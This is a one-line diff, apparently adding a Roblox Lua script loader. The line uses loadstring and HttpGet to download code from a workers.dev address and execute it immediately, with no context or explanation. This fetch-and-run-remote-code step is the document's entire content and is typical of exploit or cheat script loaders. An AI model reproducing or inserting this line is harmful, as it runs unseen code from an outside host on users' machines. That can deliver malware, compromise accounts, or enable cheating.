@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://shiny-hall-1c94.ibeeeeen156.workers.dev/"))()
